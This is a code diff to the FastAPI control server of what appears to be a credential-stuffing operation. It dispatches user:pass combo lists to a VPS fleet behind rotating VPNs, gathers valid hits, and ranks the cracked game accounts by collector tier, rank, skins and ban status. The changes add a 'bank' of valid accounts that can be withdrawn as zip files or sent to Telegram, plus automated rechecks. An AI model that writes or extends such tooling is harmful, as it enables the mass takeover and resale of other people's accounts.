@@ -31,7 +31,29 @@ from fastapi.staticfiles import StaticFiles
 from pydantic import BaseModel, Field
 
 from induk.backup import export_induk_bundle, restore_induk_bundle
-from induk.combo_split import assign_per_vps, clean_combos, extract_done_keys_from_texts, extract_recheck_combos, filter_remaining_combos, split_combos
+from induk.card_parser import (
+    AMATEUR_TO_WORLD_BUCKETS,
+    CARD_SEP as _CARD_SEP,
+    COLLECTOR_BUCKET_SET,
+    COLLECTOR_LABEL_MAP,
+    COLLECTOR_TIERS as _ALL_COLLECTOR_TIERS,
+    RANK_GROUPS,
+    extract_upas_from_card,
+    merge_bank_records,
+    normalize_collector_bucket,
+    parse_full_card,
+    parse_hit_valid_line,
+    split_full_cards as _split_full_cards_helper,
+)
+from induk.combo_split import (
+    _extract_upas_pair,
+    assign_per_vps,
+    clean_combos,
+    extract_done_keys_from_texts,
+    extract_recheck_combos,
+    filter_remaining_combos,
+    split_combos,
+)
 from induk.db import IndukDB
 from induk.provisioner import UnsupportedOSError, provision_via_ssh, render_bootstrap_script
 from induk.vpn_pool import build_vpn_tarball, interleave_and_shard, scan_vpn_folders
@@ -233,33 +255,74 @@ class GatewayReleaseBody(BaseModel):
     all: bool = False
 
 
-_COLLECTOR_TIERS = (
-    ("01_world_collector.txt", "World Collector"),
-    ("02_mega_collector.txt", "Mega Collector"),
-    ("03_exalted_collector.txt", "Exalted Collector"),
-    ("04_renowned_collector.txt", "Renowned Collector"),
-    ("05_expert_collector.txt", "Expert Collector"),
-    ("06_seasoned_collector.txt", "Seasoned Collector"),
-    ("07_junior_collector.txt", "Junior Collector"),
-    ("08_amateur_collector.txt", "Amateur Collector"),
-    ("09_collector.txt", "Collector (<1k)"),
-    ("10_belum_buat_karakter.txt", "No Character"),
-)
+class BankSyncBackupBody(BaseModel):
+    vps_ids: list[str] = Field(default_factory=list)
+    send_telegram: bool = True
+    timeout_s: float = Field(default=10.0, ge=1.0, le=30.0)
+
+
+class BankWithdrawBody(BaseModel):
+    collector_buckets: list[str] = Field(default_factory=list)
+    rank_groups: list[str] = Field(default_factory=list)
+    rank_basis: str = "now"  # "now" | "max"
+    min_skins: int = Field(default=0, ge=0, le=5000)
+    require_full_info: bool = False
+    unbind_only: bool = False
+    not_banned_only: bool = False
+    search: str = ""
+    limit: int = Field(default=0, ge=0, le=50000)
+    format: str = "zip"  # "zip" | "telegram"
+    dry_run: bool = False
+
+
+class BankRecheckBody(BaseModel):
+    preset: str = "amateur_to_world"  # "amateur_to_world" | "all" | "custom"
+    collector_buckets: list[str] = Field(default_factory=list)
+    rank_groups: list[str] = Field(default_factory=list)
+    rank_basis: str = "now"
+    min_skins: int = Field(default=0, ge=0, le=5000)
+    require_full_info: bool = False
+    unbind_only: bool = False
+    not_banned_only: bool = False
+    search: str = ""
+    source: str = "bank"  # "bank" | "outputs"
+    vps_ids: list[str] = Field(default_factory=list)
+    dry_run: bool = False
+    args: list[str] = Field(default_factory=list)
+    workers: int | str = "auto"
+    two_tab: bool | None = None
+    split_strategy: str = "weighted"
+    distribute_vpn: bool = False
+    vpn_folders: list[str] = Field(default_factory=list)
+
+
+class ServerFileSplitPushBody(BaseModel):
+    filename: str
+    vps_ids: list[str]
+    split_strategy: str = "weighted"
+    target_prefix: str = ""
+    overwrite: bool = True
+    run_now: bool = False
+    args: list[str] = Field(default_factory=list)
+    workers: int | str = "auto"
+    two_tab: bool | None = None
+    distribute_vpn: bool = False
+    vpn_folders: list[str] = Field(default_factory=list)
+
+
+class ServerFilesMergeBody(BaseModel):
+    filenames: list[str]
+    output_name: str
+    mode: str = "merge"  # "merge" | "subtract"
+    dedup: bool = True
+
+
+_COLLECTOR_TIERS = _ALL_COLLECTOR_TIERS[:10]
 
 
 def _infer_tier_bucket(card: str) -> str:
-    low = ""
-    for ln in card.splitlines():
-        if ln.lstrip().lower().startswith("collector"):
-            low = ln.lower()
-            break
-    chk = low or card.lower()
-    if "no role" in chk or "no character" in chk or "belum" in chk:
-        return "10_belum_buat_karakter.txt"
-    for fname, label in _COLLECTOR_TIERS[:8]:
-        if label.lower() in low:
-            return fname
-    return "09_collector.txt"
+    b = normalize_collector_bucket(card)
+    return "09_collector.txt" if b == "99_basic_valid.txt" else b
 
 
 class VpnDistributeBody(BaseModel):
@@ -280,6 +343,7 @@ class JobDispatchBody(BaseModel):
     workers: int | str = "auto"  # "auto" (or 0) | 1..30
     two_tab: bool | None = None
     filename: str = ""
+    output_name_override: str = ""
     distribute_vpn: bool = False
     vpn_folders: list[str] = Field(default_factory=list)
 
@@ -571,7 +635,11 @@ def create_app(
     ssh_tasks: set[asyncio.Task[None]] = set()
     prov_jobs: dict[str, dict] = {}
     job_locks: dict[str, asyncio.Lock] = {}
+    bank_lock = asyncio.Lock()
+    in_flight_withdraw: set[str] = set()
+    bank_state: dict[str, bool] = {"cleared": False}
     pending_file_rpcs: dict[str, tuple[str, asyncio.Future]] = {}
+    pending_cmd_acks: dict[str, tuple[str, asyncio.Event]] = {}
     _lookup_state: dict[str, object] = {"exec": None, "dm": None, "closing": False}
     _lookup_init_lock = __import__("threading").Lock()
 
@@ -730,8 +798,15 @@ def create_app(
     app.state.require_ui_auth = require_ui_auth
     app.state.require_agent_auth = require_agent_auth
 
-    async def _push_command_to_node(vps_id: str, cmd_type: str, payload: dict) -> dict:
+    async def _push_command_to_node(
+        vps_id: str,
+        cmd_type: str,
+        payload: dict,
+        ack_event: asyncio.Event | None = None,
+    ) -> dict:
         cmd = await db.enqueue_command(vps_id, cmd_type, payload)
+        if ack_event is not None:
+            pending_cmd_acks[cmd["cmd_id"]] = (vps_id, ack_event)
         if await hub.push_to_agent(vps_id, {"type": "command", "command": cmd}):
             await db.mark_delivered([cmd["cmd_id"]])
         return cmd
@@ -754,7 +829,7 @@ def create_app(
         tok = _issue_ui_token(86400.0)
         return {"ok": True, "token": tok, "username": resolved_user}
 
-    @app.post("/api/v1/auth/logout")
+    @app.post("/api/v1/auth/logout", dependencies=[Depends(require_ui_auth)])
     async def ui_logout(
         x_ui_token: str | None = Header(default=None, alias="X-UI-Token"),
         authorization: str | None = Header(default=None, alias="Authorization"),
@@ -878,12 +953,8 @@ def create_app(
         await asyncio.to_thread(_annotate)
         return {"jobs": jobs, "tg_configured": bool(resolved_tg_tok and resolved_tg_chat)}
 
-    _CARD_SEP = "-" * 60
-    _CARD_SPLIT_RE = re.compile(r"(?m)^-{20,}\s*$")
-
     def _split_full_cards(text: str) -> list[str]:
-        norm = (text or "").replace("\r\n", "\n").replace("\r", "\n")
-        return [blk.strip() for blk in _CARD_SPLIT_RE.split(norm) if blk.strip()]
+        return _split_full_cards_helper((text or "").replace("\r\n", "\n").replace("\r", "\n"))
 
     def _assemble_result_zip_sync(
         zip_name: str,
@@ -1002,7 +1073,7 @@ def create_app(
         if unknown:
             raise HTTPException(status_code=404, detail=f"Unknown VPS IDs: {', '.join(unknown)}")
 
-        jobs = await db.list_jobs(limit=200)
+        jobs = await db.list_jobs(limit=2000)
         jobs_dir = os.path.join(base_data, "jobs")
 
         def _discover_pairs() -> tuple[set[tuple[str, str]], list[str]]:
@@ -1100,16 +1171,17 @@ def create_app(
 
     def _canon_folder_name(raw_name: str, job_folder_map: dict[str, str]) -> str:
         mapped = str(job_folder_map.get(raw_name) or raw_name)
-        return re.sub(r"[^A-Za-z0-9._-]+", "_", mapped).strip("._-") or raw_name
+        clean = re.sub(r"[^A-Za-z0-9._-]+", "_", mapped)
+        clean = re.sub(r"\.\.+", "_", clean).strip("._-")
+        return clean or raw_name
 
     @staticmethod
     def _extract_upas_from_cards(cards: list[str]) -> list[str]:
         out: list[str] = []
         for card in cards:
-            for ln in card.splitlines():
-                if ln.lower().startswith("upas:") and ":" in ln[5:]:
-                    out.append(ln.split(":", 1)[1].strip())
-                    break
+            pair = extract_upas_from_card(card)
+            if pair:
+                out.append(pair[1])
         return out
 
     async def _collect_merged_outputs(
@@ -1124,7 +1196,7 @@ def create_app(
                 raise HTTPException(status_code=404, detail=f"Unknown VPS IDs: {', '.join(unknown)}")
         else:
             clean_ids = [n["vps_id"] for n in nodes]
-        jobs = await db.list_jobs(limit=500)
+        jobs = await db.list_jobs(limit=2000)
         job_folder_map = {
             j["job_id"]: (j.get("filename") or j["job_id"])
             for j in jobs
@@ -1417,8 +1489,9 @@ def create_app(
                                             job_mod += 1
                 return vps_mod, job_mod
 
-            vps_del, job_del = await _wipe_server_files()
-            db_res = await db.clear_outputs_and_history(clean_ids if scoped else None)
+            async with bank_lock:
+                vps_del, job_del = await _wipe_server_files()
+                db_res = await db.clear_outputs_and_history(clean_ids if scoped else None)
             server_stats = {"vps_zips": vps_del, "job_dirs": job_del, **db_res, "mode": "all"}
 
         await _broadcast_snapshot()
@@ -1491,10 +1564,135 @@ def create_app(
         await hub.broadcast_ui({"type": "job_output_ready", "job_id": jid, "vps_id": vps_id, "tg_sent": False})
         return {"ok": True, "job_id": jid}
 
+    @staticmethod
+    def _filter_zip_parsed_by_withdrawn(parsed: dict[str, str], withdrawn: set[str], *, archive_mode: bool) -> tuple[dict[str, str], bool]:
+        if not withdrawn:
+            return parsed, False
+        kept: dict[str, str] = {}
+        changed = False
+        for k, v in parsed.items():
+            if archive_mode:
+                raw_fd, rel = k.split("/", 1)
+                if raw_fd.startswith(("rc_", "recheck_")):
+                    kept[k] = v
+                    continue
+            else:
+                rel = k
+            if rel == "hit_valid.txt":
+                out_lines = []
+                for ln in v.splitlines():
+                    s = ln.strip()
+                    if not s:
+                        continue
+                    pair = _extract_upas_pair("hit_valid.txt", s)
+                    nk = f"{pair[0].lower()}:{pair[1]}" if pair and pair[1] else ""
+                    if nk and nk in withdrawn:
+                        changed = True
+                        continue
+                    out_lines.append(s)
+                if out_lines:
+                    kept[k] = "\n".join(out_lines) + "\n"
+                elif v.strip():
+                    changed = True
+            elif rel == "full_info_upas_valid.txt" or rel.startswith("full_info_by_collector/"):
+                out_cards = []
+                for card in _split_full_cards(v):
+                    up = extract_upas_from_card(card)
+                    if up and up[0] in withdrawn:
+                        changed = True
+                        continue
+                    out_cards.append(card)
+                if out_cards:
+                    kept[k] = f"\n\n{_CARD_SEP}\n\n".join(out_cards) + f"\n\n{_CARD_SEP}\n"
+                elif v.strip():
+                    changed = True
+            else:
+                kept[k] = v
+        return kept, changed
+
+    async def _ingest_parsed_zip_to_bank(parsed: dict[str, str], *, default_folder: str = "", prefer_newer: bool = False) -> dict:
+        normal_recs: list[dict] = []
+        rc_recs: list[dict] = []
+        for entry_name, raw_text in parsed.items():
+            if "/" in entry_name and not entry_name.startswith("full_info_by_collector/"):
+                fd, rel = entry_name.split("/", 1)
+            else:
+                fd, rel = default_folder, entry_name
+            dst = rc_recs if (prefer_newer or fd.startswith(("rc_", "recheck_"))) else normal_recs
+            if rel == "hit_valid.txt":
+                for ln in raw_text.splitlines():
+                    rec = parse_hit_valid_line(ln, source_folder=fd)
+                    if rec:
+                        dst.append(rec)
+            elif rel == "full_info_upas_valid.txt" or rel.startswith("full_info_by_collector/"):
+                fb = rel if rel.startswith("full_info_by_collector/") else ""
+                for card in _split_full_cards(raw_text):
+                    rec = parse_full_card(card, fallback_bucket=fb, source_folder=fd)
+                    if rec:
+                        dst.append(rec)
+        tot = {"inserted": 0, "updated": 0, "skipped_withdrawn": 0}
+        if normal_recs:
+            r1 = await db.upsert_bank_items(normal_recs, skip_withdrawn=True, prefer_newer=prefer_newer)
+            for k in tot:
+                tot[k] += r1[k]
+        if rc_recs:
+            r2 = await db.upsert_bank_items(rc_recs, skip_withdrawn=True, prefer_newer=True)
+            for k in tot:
+                tot[k] += r2[k]
+        return tot
+
+    async def _sync_all_outputs_into_bank(*, prefer_newer: bool = False) -> dict:
+        _, folders, folder_lines, folder_cards = await _collect_merged_outputs(None)
+
+        def _build_records() -> tuple[list[dict], list[dict]]:
+            norm_recs: list[dict] = []
+            rc_recs: list[dict] = []
+            ordered_folders = [f for f in folders if not f.startswith(("rc_", "recheck_"))] + [f for f in folders if f.startswith(("rc_", "recheck_"))]
+            for fd in ordered_folders:
+                dst = rc_recs if fd.startswith(("rc_", "recheck_")) else norm_recs
+                fl = folder_lines.get(fd) or {}
+                fc = folder_cards.get(fd) or {}
+                for ln in fl.get("hit_valid.txt") or ():
+                    r = parse_hit_valid_line(ln, source_folder=fd)
+                    if r:
+                        dst.append(r)
+                for card in fc.get("full_info_upas_valid.txt") or ():
+                    r = parse_full_card(card, source_folder=fd)
+                    if r:
+                        dst.append(r)
+                for rel, cards in fc.items():
+                    if not rel.startswith("full_info_by_collector/"):
+                        continue
+                    for card in cards:
+                        r = parse_full_card(card, fallback_bucket=rel, source_folder=fd)
+                        if r:
+                            dst.append(r)
+            return norm_recs, rc_recs
+
+        norm_recs, rc_recs = await asyncio.to_thread(_build_records)
+        tot = {"inserted": 0, "updated": 0, "skipped_withdrawn": 0}
+        if norm_recs:
+            r1 = await db.upsert_bank_items(norm_recs, skip_withdrawn=True, prefer_newer=prefer_newer)
+            for k in tot:
+                tot[k] += r1[k]
+        if rc_recs:
+            r2 = await db.upsert_bank_items(rc_recs, skip_withdrawn=True, prefer_newer=True)
+            for k in tot:
+                tot[k] += r2[k]
+        return tot
+
     @app.post("/api/v1/agent/hits")
     async def upload_hits(body: HitsBatchBody, vps_id: str = Depends(require_agent_auth)):
         jid = _validate_safe_id(body.job_id, "job_id")
-        inserted, received = await db.insert_hits(jid, vps_id, body.hit_type, body.lines)
+        is_valid = body.hit_type.strip().upper() == "VALID" and bool(body.lines)
+        if is_valid:
+            async with bank_lock:
+                inserted, received = await db.insert_hits(jid, vps_id, body.hit_type, body.lines)
+                recs = [r for ln in body.lines if (r := parse_hit_valid_line(ln, source_folder=jid))]
+                if recs:
+                    await db.upsert_bank_items(recs, skip_withdrawn=True, prefer_newer=jid.startswith(("rc_", "recheck_")))
+        else:
+            inserted, received = await db.insert_hits(jid, vps_id, body.hit_type, body.lines)
         await db.touch_seen(vps_id)
         if inserted > 0:
             await hub.broadcast_ui({"type": "hits_added", "job_id": jid, "vps_id": vps_id, "hit_type": body.hit_type, "inserted": inserted})
@@ -1542,20 +1740,34 @@ def create_app(
         except Exception as exc:
             raise HTTPException(status_code=400, detail="Invalid output archive zip") from exc
 
-        def _save_archive() -> None:
+        def _pack_filtered_bytes(kept: dict[str, str]) -> bytes:
+            buf = io.BytesIO()
+            with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                for rel_k, content in kept.items():
+                    zf.writestr(rel_k, content.encode("utf-8"))
+            return buf.getvalue()
+
+        def _save_archive(arc_bytes: bytes) -> None:
             vdir = os.path.join(base_data, "vps_outputs")
             os.makedirs(vdir, exist_ok=True)
             dst = os.path.join(vdir, f"{vps_id}.zip")
             tmp = f"{dst}.tmp.{secrets.token_hex(4)}"
             with open(tmp, "wb") as f:
-                f.write(raw)
+                f.write(arc_bytes)
             os.replace(tmp, dst)
 
-        async with _get_job_lock(f"arc_{vps_id}"):
-            await asyncio.to_thread(_save_archive)
+        async with bank_lock:
+            withdrawn = await db.list_withdrawn_keys()
+            async with _get_job_lock(f"arc_{vps_id}"):
+                filtered_parsed, was_stripped = await asyncio.to_thread(
+                    _filter_zip_parsed_by_withdrawn, parsed, withdrawn, archive_mode=True
+                )
+                save_raw = (await asyncio.to_thread(_pack_filtered_bytes, filtered_parsed)) if was_stripped else raw
+                await asyncio.to_thread(_save_archive, save_raw)
+            await _ingest_parsed_zip_to_bank(filtered_parsed)
         await db.touch_seen(vps_id)
         await hub.broadcast_ui({"type": "job_output_ready", "job_id": "output.zip", "vps_id": vps_id, "tg_sent": False})
-        return {"ok": True, "vps_id": vps_id, "files": len(parsed)}
+        return {"ok": True, "vps_id": vps_id, "files": len(filtered_parsed)}
 
     @app.post("/api/v1/agent/output/{job_id}")
     async def upload_agent_output(
@@ -1565,16 +1777,6 @@ def create_app(
         vps_id: str = Depends(require_agent_auth),
     ):
         jid = _validate_safe_id(job_id, "job_id")
-        job = await db.get_job(jid)
-        if jid.startswith("manual_") and (not job or not (job.get("config") or {}).get("vps_ids")):
-            await db.upsert_manual_job(jid, vps_id, "")
-            job = await db.get_job(jid)
-        if not job:
-            raise HTTPException(status_code=404, detail=f"Job not found: {jid}")
-        expected = set((job.get("config") or {}).get("vps_ids") or [])
-        if expected and vps_id not in expected:
-            raise HTTPException(status_code=403, detail="VPS not assigned to this job")
-
         chunks: list[bytes] = []
         total_rx = 0
         async for chunk in request.stream():
@@ -1585,33 +1787,60 @@ def create_app(
         raw = b"".join(chunks)
 
         try:
-            await asyncio.to_thread(_validate_and_read_output_zip, raw)
+            parsed_out = await asyncio.to_thread(_validate_and_read_output_zip, raw)
         except ValueError as ve:
             raise HTTPException(status_code=400, detail=str(ve))
         except Exception as exc:
             raise HTTPException(status_code=400, detail="Invalid output zip") from exc
 
-        async with _get_job_lock(jid):
-            def _save_and_check() -> tuple[set[str], bool]:
-                jdir = os.path.join(base_data, "jobs", jid)
-                odir = os.path.join(jdir, "outputs")
-                os.makedirs(odir, exist_ok=True)
-                zdst = os.path.join(odir, f"{vps_id}.zip")
-                ztmp = f"{zdst}.tmp.{secrets.token_hex(4)}"
-                with open(ztmp, "wb") as f:
-                    f.write(raw)
-                os.replace(ztmp, zdst)
-                if not partial:
-                    with open(os.path.join(odir, f"{vps_id}.done"), "w", encoding="utf-8") as fd:
-                        fd.write("1")
-                done = {fn[:-5] for fn in os.listdir(odir) if fn.endswith(".done")}
-                sent = os.path.isfile(os.path.join(jdir, ".tg_sent"))
-                return done, sent
+        async with bank_lock:
+            job = await db.get_job(jid)
+            if jid.startswith("manual_") and (not job or not (job.get("config") or {}).get("vps_ids")):
+                await db.upsert_manual_job(jid, vps_id, "")
+                job = await db.get_job(jid)
+            if not job:
+                raise HTTPException(status_code=404, detail=f"Job not found: {jid}")
+            expected = set((job.get("config") or {}).get("vps_ids") or [])
+            if expected and vps_id not in expected:
+                raise HTTPException(status_code=403, detail="VPS not assigned to this job")
 
-            done_vps, _ = await asyncio.to_thread(_save_and_check)
-            await db.touch_seen(vps_id)
-        if not partial and (not expected or expected.issubset(done_vps)):
-            await db.set_job_status(jid, "DONE")
+            withdrawn = await db.list_withdrawn_keys() if not jid.startswith(("rc_", "recheck_")) else set()
+            async with _get_job_lock(jid):
+                filtered_out, was_stripped = await asyncio.to_thread(
+                    _filter_zip_parsed_by_withdrawn, parsed_out, withdrawn, archive_mode=False
+                )
+                if was_stripped:
+                    buf = io.BytesIO()
+                    with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                        for rel_k, content in filtered_out.items():
+                            zf.writestr(rel_k, content.encode("utf-8"))
+                    save_raw = buf.getvalue()
+                else:
+                    save_raw = raw
+
+                def _save_and_check() -> tuple[set[str], bool]:
+                    jdir = os.path.join(base_data, "jobs", jid)
+                    odir = os.path.join(jdir, "outputs")
+                    os.makedirs(odir, exist_ok=True)
+                    zdst = os.path.join(odir, f"{vps_id}.zip")
+                    ztmp = f"{zdst}.tmp.{secrets.token_hex(4)}"
+                    with open(ztmp, "wb") as f:
+                        f.write(save_raw)
+                    os.replace(ztmp, zdst)
+                    if not partial:
+                        with open(os.path.join(odir, f"{vps_id}.done"), "w", encoding="utf-8") as fd:
+                            fd.write("1")
+                    done = {fn[:-5] for fn in os.listdir(odir) if fn.endswith(".done")}
+                    sent = os.path.isfile(os.path.join(jdir, ".tg_sent"))
+                    return done, sent
+
+                done_vps, _ = await asyncio.to_thread(_save_and_check)
+                if not partial and (not expected or expected.issubset(done_vps)):
+                    await db.set_job_status(jid, "DONE")
+                await db.touch_seen(vps_id)
+
+            folder_name = str((job.get("config") or {}).get("filename") or jid)
+            await _ingest_parsed_zip_to_bank(filtered_out, default_folder=folder_name, prefer_newer=jid.startswith(("rc_", "recheck_")))
 
         if not partial:
             await hub.broadcast_ui({"type": "job_output_ready", "job_id": jid, "vps_id": vps_id, "tg_sent": False})
@@ -1851,6 +2080,10 @@ def create_app(
             name, fp = _safe_files_subdir_path("files", cand)
         return name, fp
 
+    def _make_staged_name(raw_name: str) -> str:
+        stem = re.sub(r"[^A-Za-z0-9._-]+", "_", os.path.splitext(os.path.basename(raw_name))[0]).strip("._-")[:64] or "f"
+        return _safe_txt_filename(f"{int(time.time())}_{secrets.token_hex(4)}_{stem}.txt")
+
     def _cleanup_old_staged(max_age_s: float = 86400.0) -> None:
         sdir = os.path.join(base_data, "staged_uploads")
         if not os.path.isdir(sdir):
@@ -1877,6 +2110,7 @@ def create_app(
         if local_path:
             if (
                 local_path.startswith(("/", "~"))
+                or bool(re.match(r"^[A-Za-z]:", local_path))
                 or ".." in local_path.split("/")
                 or any(c in local_path for c in ("\n", "\r", "\x00"))
             ):
@@ -1909,7 +2143,7 @@ def create_app(
             if not w_raw.isdigit() or not (1 <= int(w_raw) <= 30):
                 raise HTTPException(status_code=400, detail="workers must be 'auto' or 1..30")
             w_val = str(int(w_raw))
-        stem_src = body.filename or (os.path.basename(local_path) if local_path else "")
+        stem_src = body.output_name_override or body.filename or (os.path.basename(local_path) if local_path else "")
         stem = re.sub(r"[^A-Za-z0-9._-]+", "_", os.path.splitext(stem_src)[0]).strip("._-")[:40]
         pfx = stem[:24] if (stem and stem[0].isalnum() and not stem.startswith("manual_")) else "job"
         job_id = f"{pfx}_{int(time.time())}_{secrets.token_hex(3)}"
@@ -1930,6 +2164,7 @@ def create_app(
                 "workers": w_val,
                 "two_tab": body.two_tab,
                 "filename": stem,
+                "per_vps_filenames": dict(body.per_vps_filenames) if body.per_vps_filenames else {},
                 "local_combo_path": local_path,
             },
         )
@@ -1986,16 +2221,22 @@ def create_app(
         combos = extract_recheck_combos(raw_lines, fname=fname_hint)
         if not combos:
             raise HTTPException(status_code=400, detail="No checkable user:pass combos found")
-        save_name, save_fp = _unique_library_txt(stem_hint, body.save_name)
-        await asyncio.to_thread(_write_bytes_atomic, save_fp, ("\n".join(combos) + "\n").encode("utf-8"))
-        job_res = None
         if body.run_now:
+            _validate_checker_args(body.args)
             nodes, _ = await db.list_nodes(offline_after_s=offline_s, stall_after_s=stall_s)
             targets = list(dict.fromkeys(_validate_safe_id(v, "vps_id") for v in (body.target_vps_ids or body.vps_ids)))
             if not targets:
                 targets = [n["vps_id"] for n in nodes if n.get("effective_state") != "OFFLINE"]
             if not targets:
                 raise HTTPException(status_code=400, detail="No target/online VPS available to run recheck")
+        else:
+            targets = []
+        save_name, save_fp = _unique_library_txt(stem_hint, body.save_name)
+        await asyncio.to_thread(_write_bytes_atomic, save_fp, ("\n".join(combos) + "\n").encode("utf-8"))
+        job_res = None
+        if body.run_now:
+            short_hint = re.sub(r"[^A-Za-z0-9_]+", "_", stem_hint).strip("_")[:14] or "valid"
+            out_override = f"rc_{short_hint}_{time.strftime('%m%d_%H%M%S', time.gmtime())}_{secrets.token_hex(2)}"[:38]
             job_res = await _dispatch_job_internal(
                 JobDispatchBody(
                     vps_ids=targets,
@@ -2006,6 +2247,7 @@ def create_app(
                     workers=body.workers,
                     two_tab=body.two_tab,
                     filename=save_name,
+                    output_name_override=out_override,
                     distribute_vpn=body.distribute_vpn,
                     vpn_folders=body.vpn_folders,
                 )
@@ -2021,17 +2263,19 @@ def create_app(
     @app.post("/api/v1/results/recheck-valid", dependencies=[Depends(require_ui_auth)])
     async def recheck_all_valid(body: RecheckValidBody):
         _, folders, folder_lines, folder_cards = await _collect_merged_outputs(body.vps_ids or None)
-        raw_lines: list[str] = []
+        line_hits: list[str] = []
+        card_hits: list[str] = []
         for fd in folders:
             fl = folder_lines.get(fd) or {}
             fc = folder_cards.get(fd) or {}
             if fl.get("hit_valid.txt"):
-                raw_lines.extend(fl["hit_valid.txt"])
+                line_hits.extend(fl["hit_valid.txt"])
             if fc.get("full_info_upas_valid.txt"):
-                raw_lines.extend(_extract_upas_from_cards(fc["full_info_upas_valid.txt"]))
+                card_hits.extend(_extract_upas_from_cards(fc["full_info_upas_valid.txt"]))
+        merged_raw = extract_recheck_combos(line_hits, fname="hit_valid.txt") + extract_recheck_combos(card_hits, fname="upas")
         return await _recheck_extract_save_run(
-            raw_lines,
-            fname_hint="hit_valid.txt",
+            merged_raw,
+            fname_hint="upas",
             stem_hint="recheck_valid",
             body=body,
         )
@@ -2054,11 +2298,15 @@ def create_app(
                     st = os.stat(fp)
                     lc = 0
                     with open(fp, "rb") as f:
+                        last_b = b""
                         while True:
                             blk = f.read(65536)
                             if not blk:
                                 break
                             lc += blk.count(b"\n")
+                            last_b = blk[-1:]
+                        if st.st_size > 0 and last_b != b"\n":
+                            lc += 1
                     items.append({"name": fn, "size": st.st_size, "lines": lc, "mtime": int(st.st_mtime)})
             items.sort(key=lambda x: (-x["mtime"], x["name"]))
             return items
@@ -2068,7 +2316,13 @@ def create_app(
     @app.post("/api/v1/files/server/upload", dependencies=[Depends(require_ui_auth)])
     async def upload_server_file(file: UploadFile = File(...), name: str = Form(default="")):
         raw = await _read_upload_limited(file)
-        fname, fp = _safe_files_subdir_path("files", name or (file.filename or "upload.txt"), allow_add_ext=bool(name), sanitize_upload=not bool(name))
+        clean_name = name.strip()
+        fname, fp = _safe_files_subdir_path(
+            "files",
+            clean_name or (file.filename or "upload.txt").strip() or "upload.txt",
+            allow_add_ext=bool(clean_name),
+            sanitize_upload=not bool(clean_name),
+        )
         await asyncio.to_thread(_write_bytes_atomic, fp, raw)
         lines = sum(1 for ln in raw.decode("utf-8", errors="ignore").splitlines() if ln.strip())
         return {"ok": True, "filename": fname, "size": len(raw), "lines": lines}
@@ -2137,7 +2391,7 @@ def create_app(
         fname, fp = _safe_files_subdir_path("files", body.filename)
         if not os.path.isfile(fp):
             raise HTTPException(status_code=404, detail="Server file not found")
-        dst_name = _safe_txt_filename(body.target_name or fname, allow_add_ext=True)
+        dst_name = _safe_txt_filename(body.target_name.strip() or fname, allow_add_ext=True)
         dedup_ids = list(dict.fromkeys(_validate_safe_id(v, "vps_id") for v in body.vps_ids))
         if not dedup_ids:
             raise HTTPException(status_code=400, detail="No VPS selected")
@@ -2217,17 +2471,18 @@ def create_app(
         if unknown:
             raise HTTPException(status_code=404, detail=f"Unknown VPS IDs: {', '.join(unknown)}")
         await asyncio.to_thread(_cleanup_old_staged)
+        clean_fn = filename.strip()
         target_name = _safe_txt_filename(
-            filename or (file.filename or "upload.txt"),
-            allow_add_ext=bool(filename),
-            sanitize_upload=not bool(filename),
+            clean_fn or (file.filename or "upload.txt").strip() or "upload.txt",
+            allow_add_ext=bool(clean_fn),
+            sanitize_upload=not bool(clean_fn),
         )
         if save_to_server:
             _, sfp = _safe_files_subdir_path("files", target_name)
             await asyncio.to_thread(_write_bytes_atomic, sfp, raw)
             furl = f"/api/v1/agent/files/{target_name}"
         else:
-            staged_name = f"{int(time.time())}_{secrets.token_hex(4)}_{target_name}"
+            staged_name = _make_staged_name(target_name)
             _, sfp = _safe_files_subdir_path("staged_uploads", staged_name)
             await asyncio.to_thread(_write_bytes_atomic, sfp, raw)
             furl = f"/api/v1/agent/staged/{staged_name}"
@@ -2255,25 +2510,28 @@ def create_app(
             if "/" not in norm or ".." in norm or not _is_allowed_output_entry(norm.split("/", 1)[1]) or not _VPS_ID_PAT.match(norm.split("/", 1)[0]):
                 raise HTTPException(status_code=422, detail="Invalid output file path")
             clean_path = norm
-        ws = hub.agent_sockets.get(vid)
-        if ws is None:
+        if vid not in hub.agent_sockets:
             raise HTTPException(status_code=503, detail=f"VPS {vid} WebSocket is offline")
         req_id = secrets.token_urlsafe(16)
         fut: asyncio.Future = asyncio.get_running_loop().create_future()
         pending_file_rpcs[req_id] = (vid, fut)
         try:
-            await asyncio.wait_for(
-                ws.send_json({
+            pushed = await hub.push_to_agent(
+                vid,
+                {
                     "type": "fetch_file",
                     "req_id": req_id,
                     "scope": scope,
                     "path": clean_path,
                     "upload_url": f"/api/v1/agent/file-rpc/{req_id}",
                     "max_bytes": 20 * 1024 * 1024,
-                }),
-                timeout=5.0,
+                },
             )
+            if not pushed:
+                raise HTTPException(status_code=503, detail=f"VPS {vid} WebSocket send failed")
             raw = await asyncio.wait_for(fut, timeout=30.0)
+        except HTTPException:
+            raise
         except asyncio.TimeoutError as exc:
             raise HTTPException(status_code=504, detail=f"Timed out fetching file from {vid}") from exc
         except FileNotFoundError as exc:
@@ -2312,7 +2570,7 @@ def create_app(
         if len(raw) > 50 * 1024 * 1024:
             raise HTTPException(status_code=413, detail="Content exceeds 50MB limit")
         await asyncio.to_thread(_cleanup_old_staged)
-        staged_name = f"{int(time.time())}_{secrets.token_hex(4)}_{fname}"
+        staged_name = _make_staged_name(fname)
         _, sfp = _safe_files_subdir_path("staged_uploads", staged_name)
         await asyncio.to_thread(_write_bytes_atomic, sfp, raw)
         cmd = await _push_command_to_node(
@@ -2344,7 +2602,7 @@ def create_app(
         elif scope == "output":
             norm = path.replace("\\", "/").strip("/")
             parts = norm.split("/")
-            if not _VPS_ID_PAT.match(parts[0]) or ".." in parts:
+            if not _VPS_ID_PAT.match(parts[0]) or ".." in norm or ".." in parts:
                 raise HTTPException(status_code=422, detail="Invalid output path")
             if len(parts) > 1 and not _is_allowed_output_entry("/".join(parts[1:])):
                 raise HTTPException(status_code=422, detail="Invalid output file")
@@ -2458,7 +2716,7 @@ def create_app(
         fc = folder_cards.get(fd) or {}
         if fname in fc:
             raw_lines = _extract_upas_from_cards(fc[fname])
-            hint = "hit_valid.txt"
+            hint = "upas"
         elif fname in fl:
             raw_lines = fl[fname]
             hint = fname
@@ -2478,7 +2736,7 @@ def create_app(
         if fname and not _is_allowed_output_entry(fname):
             raise HTTPException(status_code=422, detail="Disallowed output filename")
         nodes, _ = await db.list_nodes(offline_after_s=offline_s, stall_after_s=stall_s)
